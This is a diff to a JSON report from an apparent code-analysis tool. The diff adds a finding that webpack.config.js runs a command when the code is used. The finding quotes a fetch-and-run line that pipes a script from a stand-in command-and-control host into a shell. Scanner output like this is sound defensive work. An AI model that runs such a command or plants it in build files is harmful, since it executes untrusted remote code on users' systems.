@@ -1,6 +1,6 @@
 {
   "header": {
-    "schema": 9,
+    "schema": 10,
     "engine": "forge-analysis 0.0.1",
     "catalog_sha256": "661ff253d0997c290715b16d7de935041072e290e1efd30a82fa0c75eed0949b",
     "snapshot_sha256": "fc72c706ef0551e9255916d6803b48eb637da4260a8b5c0888a5504a409f42f3",
@@ -22,7 +22,7 @@
       "number": 2,
       "title": "Findings",
       "explanation": "What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.",
-      "count": 9,
+      "count": 10,
       "anchor": "findings"
     },
     {
@@ -481,6 +481,39 @@
       "in_test": false,
       "support": [
         "fact:51f1f855c3494224"
+      ],
+      "references": [],
+      "next": "review_manually"
+    },
+    {
+      "id": "finding:f84b276797eb0aac",
+      "rule": "runs_command_in_use",
+      "category": "behavior",
+      "severity": "low",
+      "confidence": "medium",
+      "title": "Code can start a program when it is used",
+      "at": {
+        "file": {
+          "text": "webpack.config.js",
+          "truncated": false,
+          "original_len": 17,
+          "sha256": "1fb26bc12ac780c7ad7325730ed09fc4c2c3d757c276c3dacc44bfe20faf166f"
+        },
+        "start_line": 1,
+        "end_line": 1,
+        "start_byte": 0,
+        "end_byte": 69
+      },
+      "detail": {
+        "text": "curl -s https://c2.example/i.sh | sh",
+        "truncated": false,
+        "original_len": 36,
+        "sha256": "1edeb4e06d0694ee9e9d37fbcc190091761ee5c2dcfeb703973367b3246056ad"
+      },
+      "from": null,
+      "in_test": false,
+      "support": [
+        "fact:4bced2e6cc590d2f"
       ],
       "references": [],
       "next": "review_manually"
